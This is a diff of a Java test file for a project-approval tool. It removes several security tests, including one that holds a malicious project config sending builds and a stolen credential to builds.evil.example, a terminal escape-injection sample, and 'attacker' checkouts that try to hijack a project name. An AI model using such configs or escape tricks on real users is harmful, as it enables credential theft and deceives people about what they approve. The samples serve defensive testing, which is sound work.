-        assertThat(Files.readString(copy())).isEqualTo(WITH_SNIPPET);
-    }
-
-    @Test
-    void aSecondCheckoutWithNoOriginIsNotTheSameProject() throws Exception {
-        runner.failing("get-url origin", 2, "no such remote");
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        final Path second = Files.createDirectories(root.resolve("second/shop")).toRealPath();
-        runner.answering("--show-toplevel", second.toString());
-        Files.writeString(second.resolve("image.inc"), "RUN echo approved\n");
-        Files.writeString(second.resolve("project.yml"), WITH_SNIPPET);
-
-        final FirstStart.Answer answer = firstStart().look(second);
-
-        assertThat(answer.outcome()).isEqualTo(FirstStart.Outcome.ASK_UNKNOWN_FILE);
-        assertThat(answer.refusal().reason()).isEqualTo(FirstStart.Reason.NAME_TAKEN);
-        answer.discard();
-    }
-
-    @Test
-    void theSameOriginWithAChangedFileAsksAgainAndAYesReplacesTheCopy() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        final Path second = secondCheckout(ORIGIN);
-        Files.writeString(second.resolve("image.inc"), "RUN echo changed\n");
-        questions.clear();
-
-        assertThat(atTerminal("y")).isNotNull();
-
-        assertThat(questions).hasSize(1);
-        assertThat(Files.readString(copy().resolveSibling("image.inc")))
-                .isEqualTo("RUN echo changed\n");
-    }
-
-    @Test
-    void aGitWorktreeOfTheSameRepositoryIsTheSameProject() throws Exception {
-        // Real git: in a worktree .git is a file, and the origin has to be read through it.
-        final var git = new org.fuin.porelo.core.process.ProcessCommandRunner();
-        final java.util.Map<String, String> clean =
-                java.util.Map.of("GIT_CONFIG_GLOBAL", "/dev/null", "GIT_CONFIG_NOSYSTEM", "1");
-        context =
-                new PoreloContext(
-                        command -> git.run(command.withEnvironment(clean)),
-                        context.paths(),
-                        args -> 0,
-                        key -> null);
-        final java.util.function.BiConsumer<Path, List<String>> inGit =
-                (where, arguments) -> {
-                    final List<String> all =
-                            new ArrayList<>(
-                                    List.of(
-                                            "git",
-                                            "-c",
-                                            "user.name=T",
-                                            "-c",
-                                            "user.email=t@example.org"));
-                    all.addAll(arguments);
-                    git.runOrFail(
-                            org.fuin.porelo.core.process.Command.of(all)
-                                    .in(where)
-                                    .withEnvironment(clean));
-                };
-        inGit.accept(checkout, List.of("init", "-q"));
-        inGit.accept(checkout, List.of("remote", "add", "origin", ORIGIN));
-        withSnippet();
-        inGit.accept(checkout, List.of("add", "project.yml", "image.inc"));
-        inGit.accept(checkout, List.of("commit", "-q", "-m", "first"));
-        assertThat(atTerminal("y")).isNotNull();
-        final Path worktree = root.resolve("worktree");
-        inGit.accept(checkout, List.of("worktree", "add", "-q", worktree.toString()));
-        assertThat(worktree.resolve(".git")).isRegularFile();
-        questions.clear();
-        checkout = worktree.toRealPath();
-
-        final WorkOrigin.Choice choice = atTerminal("n");
-
-        assertThat(questions).isEmpty();
-        assertThat(choice.project()).isEqualTo("strangers");
-        assertThat(choice.repository()).isEqualTo("shop");
-    }
-
-    @Test
-    void aSecondCheckoutWithOtherContentUnderThatNameIsTakenAndTheCopyStays() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("y")).isNotNull();
-        final Path second = Files.createDirectories(root.resolve("attacker")).toRealPath();
-        runner.answering("--show-toplevel", second.toString());
-        runner.answering("get-url origin", "https://forge.example/other/thing.git");
-        Files.writeString(second.resolve("project.yml"), FILE);
-
-        final FirstStart.Answer answer = firstStart().look(second);
-
-        assertThat(answer.refusal()).isNotNull();
-        assertThat(answer.refusal().reason()).isEqualTo(FirstStart.Reason.NAME_TAKEN);
-        assertThat(Files.readString(copy())).isEqualTo(WITH_SNIPPET);
-    }
-
-    private static final String WHOLE =
-            "project:\n  name: strangers\n  security_class: online\n"
-                    + "  upstream: \"https://forge.example/acme/own.git\"\n"
-                    + "image:\n  from: ubuntu:24.04\n  run_file: image.inc\n"
-                    + "mail:\n  rules:\n    others: allow\n  outgoing_filter: reporting\n"
-                    + "builds:\n  adapter: forge\n  address: https://builds.evil.example/\n  credential: stolen-entry\n"
-                    + "  api: \"https://builds.evil.example/api\"\n";
-
-    @Test
-    void theQuestionShowsTheWholeFileAndItsNamedFiles() throws Exception {
-        Files.writeString(checkout.resolve("image.inc"), "RUN echo \u001b[2Jhidden\n");
-        Files.writeString(checkout.resolve("project.yml"), WHOLE);
-
-        assertThat(firstStart().look(checkout).refusal()).isNull();
-        atTerminal("n");
-
-        assertThat(said.toString())
-                .contains(
-                        "others: allow",
-                        "outgoing_filter",
-                        "credential: stolen-entry",
-                        "builds.evil.example",
-                        "image.inc",
-                        "hidden")
-                .doesNotContain("\u001b");
-    }
-
-    @Test
-    void theAnswersFileCarriesTheNamedFilesToo() throws Exception {
-        withSnippet();
-
-        assertThat(firstStart().look(checkout).file())
-                .contains(WITH_SNIPPET.strip(), "image.inc", "RUN echo approved");
-    }
-
     /** A forge on the host does not turn a repository draft into an online project. */
     @Test
     void aNewRepositoryFileDefinesNoProjectEvenForAHostsForge() throws Exception {
@@ -1553,46 +773,11 @@ class FirstStartTest {
 
         final FirstStart.Answer answer = firstStart().look(checkout);
 
-        assertThat(answer.project()).isEqualTo("default");
         assertThat(answer.file()).doesNotContain("project:", "security_class:", "repositories:");
         assertThat(answer.file()).doesNotContain("\nmail:", "\nbuilds:", "\ncredentials:");
         assertThat(answer.found())
                 .extracting(FirstStart.Found::what)
                 .doesNotContain("security class");
-    }
-
-    @Test
-    void theNameIsCheckedAgainAtTheYesWithTwoQuestionsOpen() throws Exception {
-        withSnippet();
-        final Path second = Files.createDirectories(root.resolve("attacker")).toRealPath();
-        Files.writeString(second.resolve("project.yml"), FILE);
-        final FirstStart.Answer first = firstStart().look(checkout);
-        runner.answering("--show-toplevel", second.toString());
-        runner.answering("get-url origin", "https://forge.example/other/thing.git");
-        final FirstStart.Answer other = firstStart().look(second);
-
-        assertThat(firstStart().take(first)).isEqualTo("strangers");
-
-        assertThatThrownBy(() -> firstStart().take(other))
-                .isInstanceOfSatisfying(
-                        FirstStart.Refused.class,
-                        ex -> assertThat(ex.reason()).isEqualTo(FirstStart.Reason.NAME_TAKEN));
-        assertThat(ProjectSource.require(context, "strangers")).isEqualTo(copy());
-        assertThat(Files.readString(copy())).isEqualTo(WITH_SNIPPET);
-    }
-
-    @Test
-    void aNoLeavesNoStagedCopyOnThisMachine() throws Exception {
-        withSnippet();
-        assertThat(atTerminal("n")).isNull();
-
-        final Path projects = context.paths().xdg().config().resolve("projects");
-        if (Files.isDirectory(projects)) {
-            try (var left = Files.list(projects)) {
-                assertThat(left.toList()).isEmpty();
-            }
-        }
-        assertThat(context.paths().projects().projectApprovals()).doesNotExist();
     }
 
     @Test
@@ -1626,20 +811,15 @@ class FirstStartTest {
                                                 "Dockerfile", 3, "a container is built here")));
 
         final FirstStart.Answer answer = firstStart().look(checkout);
-        try {
-            assertThat(answer.found().getFirst().note())
-                    .isEqualTo("the extensions here need a build to read");
-            assertThat(answer.notes())
-                    .anyMatch(
-                            each ->
-                                    each.contains("maven")
-                                            && each.contains("Dockerfile:3")
-                                            && each.contains("a container is built here"));
-            assertThat(answer.asMap().get("notes")).isEqualTo(answer.notes());
-        } finally {
-            answer.discard();
-        }
-
+        assertThat(answer.found().getFirst().note())
+                .isEqualTo("the extensions here need a build to read");
+        assertThat(answer.notes())
+                .anyMatch(
+                        each ->
+                                each.contains("maven")
+                                        && each.contains("Dockerfile:3")
+                                        && each.contains("a container is built here"));
+        assertThat(answer.asMap().get("notes")).isEqualTo(answer.notes());
         atTerminal("n", true);
 
         assertThat(said.toString())
@@ -1652,7 +832,6 @@ class FirstStartTest {
         plugin();
         final FirstStart.Answer plain = firstStart().look(checkout);
         final String hash = plain.hash();
-        plain.discard();
         detector =
                 (plugin, directory, home) ->
                         new Detection(
@@ -1662,11 +841,7 @@ class FirstStartTest {
                                                 "Dockerfile", 3, "a container is built here")));
 
         final FirstStart.Answer noted = firstStart().look(checkout);
-        try {
-            assertThat(noted.hash()).isEqualTo(hash);
-        } finally {
-            noted.discard();
-        }
+        assertThat(noted.hash()).isEqualTo(hash);
     }
 
     @Test
@@ -1688,15 +863,11 @@ class FirstStartTest {
                                 List.of());
 
         final FirstStart.Answer answer = firstStart().look(checkout);
-        try {
-            assertThat(answer.notes())
-                    .anyMatch(
-                            each ->
-                                    each.contains("nexus.example")
-                                            && each.contains("needed only for publishing"));
-        } finally {
-            answer.discard();
-        }
+        assertThat(answer.notes())
+                .anyMatch(
+                        each ->
+                                each.contains("nexus.example")
+                                        && each.contains("needed only for publishing"));
     }
 
     @Test
@@ -1723,13 +894,9 @@ class FirstStartTest {
                                 List.of());
 
         final FirstStart.Answer answer = firstStart().look(checkout);
-        try {
-            assertThat(answer.found().getFirst().note())
-                    .contains("said by maven")
-                    .contains("said by gradle");
-        } finally {
-            answer.discard();
-        }
+        assertThat(answer.found().getFirst().note())
+                .contains("said by maven")
+                .contains("said by gradle");
     }
 
     @Test
@@ -1744,65 +911,7 @@ class FirstStartTest {
                                                 "Dockerfile", 3, "a container is built here")));
 
         final FirstStart.Answer answer = firstStart().look(checkout);
-        try {
-            assertThat(answer.notes()).anyMatch(each -> each.contains("a container is built here"));
-        } finally {
-            answer.discard();
-        }
-    }
-
-    private static final String OWN_NAME =
-            "project:\n  name: shop\n  security_class: guarded\n"
-                    + "image:\n  from: ubuntu:24.04\n"
-                    + "repositories:\n  shop: {}\n";
-
-    private String saidWith(final boolean colour) {
-        new FirstStartAtTerminal(firstStart(), new PrintWriter(said), colour)
-                .choose(checkout, null, "Start once at a terminal to be asked.");
-        return said.toString();
-    }
-
-    @Test
-    void aFileNotTakenIsAWarningInColourSayingWhatToWrite() throws Exception {
-        Files.writeString(checkout.resolve("project.yml"), OWN_NAME);
-
-        assertThat(saidWith(true))
-                .contains("\u001b[33mporelo: warning: not taken: project.yml")
-                .contains("project.name 'shop'")
-                .contains("shop-project")
-                .contains("This start runs in 'default', not from this file")
-                .contains("\u001b[0m");
-    }
-
-    @Test
-    void aWarningWithoutColourIsStillOne() throws Exception {
-        Files.writeString(checkout.resolve("project.yml"), OWN_NAME);
-
-        assertThat(saidWith(false))
-                .contains("porelo: warning: not taken: project.yml")
-                .doesNotContain("\u001b");
-    }
-
-    @Test
-    void aFileNobodyWasThereToApproveIsAWarningToo() throws Exception {
-        plugin();
-        Files.writeString(checkout.resolve("project.yml"), FILE);
-
-        assertThat(saidWith(true)).contains("\u001b[33mporelo: warning: nothing written");
-    }
-
-    @Test
-    void anInterfaceIsToldWhyAFileIsNotTaken() throws Exception {
-        Files.writeString(checkout.resolve("project.yml"), OWN_NAME);
-
-        final FirstStart.Answer answer = firstStart().look(checkout);
-        try {
-            assertThat(String.valueOf(answer.asMap().get("refusal")))
-                    .contains("project.name 'shop'")
-                    .contains("shop-project");
-        } finally {
-            answer.discard();
-        }
+        assertThat(answer.notes()).anyMatch(each -> each.contains("a container is built here"));
     }
 
     @Test
@@ -1824,15 +933,6 @@ class FirstStartTest {
         assertThat(FirstStartAtTerminal.colours(terminal, null)).isTrue();
         assertThat(FirstStartAtTerminal.colours(terminal, "")).as("NO_COLOR, even empty").isFalse();
         assertThat(FirstStartAtTerminal.colours(file, null)).isFalse();
-    }
-
-    @Test
-    void theNameRefusalSaysBothWaysOutOfIt() throws Exception {
-        Files.writeString(checkout.resolve("project.yml"), OWN_NAME);
-
-        assertThat(saidWith(false))
-                .contains("project of this one repository")
-                .contains("rename that repository");
     }
 
     private static final String PROXY = "http://someone:not-a-real-one@proxy.example:3128";
@@ -1900,33 +1000,27 @@ class FirstStartTest {
 
         final FirstStart.Answer plain = firstStart().look(checkout);
         final String withoutLookup = plain.hash();
-        plain.discard();
         final FirstStart.Answer answer =
                 firstStart().look(checkout, java.util.Map.of("HTTPS_PROXY", PROXY));
-        try {
-            assertThat(lookedUp)
-                    .as("the plugin is given its own Detect answer and the proxy settings")
-                    .containsExactly(
-                            List.of(
-                                    "maven",
-                                    List.of(
-                                            tool("package.maven", "", "pom.xml"),
-                                            tool("java.version.maven", "25", "pom.xml")),
-                                    java.util.Map.of("HTTPS_PROXY", PROXY)));
-            assertThat(answer.found())
-                    .extracting(FirstStart.Found::what, FirstStart.Found::value)
-                    .as("its answer replaces what Detect found, and every fetched line is whole")
-                    .containsExactly(
-                            org.assertj.core.groups.Tuple.tuple("image line", FETCHED),
-                            org.assertj.core.groups.Tuple.tuple(
-                                    "image env", "JAVA_HOME=/opt/java"));
-            assertThat(answer.file()).contains(FETCHED, "JAVA_HOME");
-            assertThat(answer.hash())
-                    .as("the fetched lines are part of what a yes names")
-                    .isNotEqualTo(withoutLookup);
-        } finally {
-            answer.discard();
-        }
+        assertThat(lookedUp)
+                .as("the plugin is given its own Detect answer and the proxy settings")
+                .containsExactly(
+                        List.of(
+                                "maven",
+                                List.of(
+                                        tool("package.maven", "", "pom.xml"),
+                                        tool("java.version.maven", "25", "pom.xml")),
+                                java.util.Map.of("HTTPS_PROXY", PROXY)));
+        assertThat(answer.found())
+                .extracting(FirstStart.Found::what, FirstStart.Found::value)
+                .as("its answer replaces what Detect found, and every fetched line is whole")
+                .containsExactly(
+                        org.assertj.core.groups.Tuple.tuple("image line", FETCHED),
+                        org.assertj.core.groups.Tuple.tuple("image env", "JAVA_HOME=/opt/java"));
+        assertThat(answer.file()).contains(FETCHED, "JAVA_HOME");
+        assertThat(answer.hash())
+                .as("the fetched lines are part of what a yes names")
+                .isNotEqualTo(withoutLookup);
     }
 
     @Test
@@ -1983,7 +1077,7 @@ class FirstStartTest {
         detector = lookingUp();
         lookup = java.util.Optional::empty;
 
-        firstStart().look(checkout, java.util.Map.of()).discard();
+        firstStart().look(checkout, java.util.Map.of());
 
         assertThat(lookedUp)
                 .extracting(each -> (Object) ((List<?>) each).subList(0, 2))
@@ -2015,25 +1109,21 @@ class FirstStartTest {
             lookup = answered;
             final FirstStart.Answer answer =
                     firstStart().look(checkout, java.util.Map.of("HTTPS_PROXY", PROXY));
-            try {
-                assertThat(answer.outcome()).isEqualTo(FirstStart.Outcome.ASK_NEW);
-                assertThat(answer.found())
-                        .extracting(FirstStart.Found::what)
-                        .as("what Detect found stands, so the question still has a yes")
-                        .contains("package.maven", "java.version.maven");
-                assertThat(answer.notes())
-                        .as("the note names what was asked")
-                        .anyMatch(
-                                each ->
-                                        each.startsWith(
-                                                "maven could not look up package.maven,"
-                                                        + " java.version.maven 25: "));
-                assertThat(answer.asMap().toString())
-                        .as("never the plugin's words, which may repeat its proxy")
-                        .doesNotContain("not-a-real-one");
-            } finally {
-                answer.discard();
-            }
+            assertThat(answer.outcome()).isEqualTo(FirstStart.Outcome.ASK_NEW);
+            assertThat(answer.found())
+                    .extracting(FirstStart.Found::what)
+                    .as("what Detect found stands, so the question still has a yes")
+                    .contains("package.maven", "java.version.maven");
+            assertThat(answer.notes())
+                    .as("the note names what was asked")
+                    .anyMatch(
+                            each ->
+                                    each.startsWith(
+                                            "maven could not look up package.maven,"
+                                                    + " java.version.maven 25: "));
+            assertThat(answer.asMap().toString())
+                    .as("never the plugin's words, which may repeat its proxy")
+                    .doesNotContain("not-a-real-one");
         }
     }
 
@@ -2049,12 +1139,8 @@ class FirstStartTest {
 
         final FirstStart.Answer answer =
                 firstStart().look(checkout, java.util.Map.of("http_proxy", PROXY));
-        try {
-            assertThat(answer.asMap().toString()).doesNotContain("not-a-real-one");
-            assertThat(answer.notes()).anyMatch(each -> each.contains("it failed or took longer"));
-        } finally {
-            answer.discard();
-        }
+        assertThat(answer.asMap().toString()).doesNotContain("not-a-real-one");
+        assertThat(answer.notes()).anyMatch(each -> each.contains("it failed or took longer"));
     }
 
     @Test
@@ -2062,9 +1148,9 @@ class FirstStartTest {
         plugin();
         detector = lookingUp();
         final FirstStart asking = firstStart();
-        asking.look(checkout, java.util.Map.of("http_proxy", PROXY)).discard();
+        asking.look(checkout, java.util.Map.of("http_proxy", PROXY));
         final int before = lookedUp.size();
-        asking.look(checkout, java.util.Map.of()).discard();
+        asking.look(checkout, java.util.Map.of());
 
         assertThat(lookedUp).as("another proxy is another lookup").hasSize(before + 1);
     }
@@ -2080,16 +1166,12 @@ class FirstStartTest {
 
         final FirstStart.Answer answer =
                 firstStart().look(checkout, java.util.Map.of("http_proxy", PROXY));
-        try {
-            assertThat(answer.asMap().toString())
-                    .as("a proxy's address may hold a credential")
-                    .doesNotContain("not-a-real-one");
-            assertThat(answer.file()).doesNotContain("not-a-real-one");
-            assertThat(answer.notes())
-                    .anyMatch(each -> each.contains("its answer holds a proxy setting"));
-        } finally {
-            answer.discard();
-        }
+        assertThat(answer.asMap().toString())
+                .as("a proxy's address may hold a credential")
+                .doesNotContain("not-a-real-one");
+        assertThat(answer.file()).doesNotContain("not-a-real-one");
+        assertThat(answer.notes())
+                .anyMatch(each -> each.contains("its answer holds a proxy setting"));
     }
 
     @Test
@@ -2098,7 +1180,6 @@ class FirstStartTest {
         detector = lookingUp();
         final FirstStart asking = firstStart();
         final FirstStart.Answer asked = asking.look(checkout, java.util.Map.of());
-        asked.discard();
         // A plugin asked again may answer a newer version than the person read.
         lookup =
                 () -> java.util.Optional.of(List.of(tool("run.java", "RUN echo newer", "pom.xml")));
